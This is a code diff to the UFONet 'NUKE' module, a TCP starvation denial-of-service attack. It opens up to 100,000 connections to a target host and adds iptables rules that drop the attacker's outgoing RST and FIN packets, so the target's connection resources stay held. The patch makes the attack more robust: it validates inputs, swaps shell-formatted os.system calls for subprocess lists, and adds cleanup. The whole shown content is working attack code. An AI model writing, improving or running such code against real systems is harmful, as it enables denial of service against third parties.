@@ -10,7 +10,7 @@ with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
 from core._target import target_host_port
-import sys, socket, select, os, time
+import sys, socket, select, os, time, ipaddress, subprocess
 from urllib.parse import urlparse
 
 # UFONet TCP Starvation (NUKE)
@@ -20,8 +20,39 @@ def connect(ip, port):
     s.connect_ex((ip, port))
     return s
 
+def _iptables(action, flag, ip, port):
+    try:
+        subprocess.run(["iptables", action, "OUTPUT", "-d", str(ip), "-p", "tcp", "--dport", str(port), "--tcp-flags", flag, flag, "-j", "DROP"], shell=False, timeout=10)
+    except Exception:
+        pass
+
+def _valid_ipv4(ip):
+    try:
+        ipaddress.IPv4Address(ip)
+        return True
+    except Exception:
+        return False
+
 def nukeize(ip, port, rounds):
+    if not _valid_ipv4(ip):
+        print("[Error] [AI] [NUKE] Target did not resolve to an IPv4 -> [Aborting!]")
+        return
+    try:
+        port = int(port)
+    except Exception:
+        print("[Error] [AI] [NUKE] Invalid port -> [Aborting!]")
+        return
+    if not (0 < port <= 65535):
+        print("[Error] [AI] [NUKE] Port out of range -> [Aborting!]")
+        return
+    try:
+        rounds = max(1, min(int(rounds), 100000))
+    except Exception:
+        rounds = 101
     n=0
+    rules=False
+    epoll = None
+    connections = {}
     try: # RFC793 will lacks an exception if reset is not sent
         if sys.platform.startswith("linux"):
             import resource
@@ -29,27 +60,36 @@ def nukeize(ip, port, rounds):
                 resource.setrlimit(resource.RLIMIT_NOFILE, (100000, 100000)) # modify kernel ulimit to: 100000
             except (ValueError, OSError):
                 pass
-            os.system("iptables -A OUTPUT -d %s -p tcp --dport %d --tcp-flags RST RST -j DROP"%(ip, port)) # modify IPTABLES
-            os.system("iptables -A OUTPUT -d %s -p tcp --dport %d --tcp-flags FIN FIN -j DROP"%(ip, port))
+            _iptables("-A", "RST", ip, port) # modify IPTABLES
+            _iptables("-A", "FIN", ip, port)
+            rules=True
             epoll = select.epoll()
-        else:
-            epoll = None
-        connections = {}
-        for x in range (0,int(rounds)):
+        for x in range (0, rounds):
             try:
                 n=n+1
                 s = connect(ip, port)
                 print("[Info] [AI] [NUKE] Firing 'nuke' ["+str(n)+"] -> [SHOCKING!]")
-                connections[s.fileno()] = s 
+                connections[s.fileno()] = s
                 if epoll:
                     epoll.register(s.fileno(), select.EPOLLOUT|select.EPOLLONESHOT)
             except Exception:
                 print("[Error] [AI] [NUKE] Failed to engage with 'nuke' ["+str(n)+"]")
-        if sys.platform.startswith("linux"):
-            os.system('iptables -D OUTPUT -d %s -p tcp --dport %d --tcp-flags FIN FIN -j DROP' %(ip, port)) # restore IPTABLES
-            os.system('iptables -D OUTPUT -d %s -p tcp --dport %d --tcp-flags RST RST -j DROP' %(ip, port))
     except Exception:
         print("[Error] [AI] [NUKE] Failing to engage... -> Is still target online? -> [Checking!]")
+    finally:
+        for s in list(connections.values()):
+            try:
+                s.close()
+            except Exception:
+                pass
+        if epoll:
+            try:
+                epoll.close()
+            except Exception:
+                pass
+        if rules:
+            _iptables("-D", "FIN", ip, port) # restore IPTABLES
+            _iptables("-D", "RST", ip, port)
 
 class NUKE(object):
     def attacking(self, target, rounds):
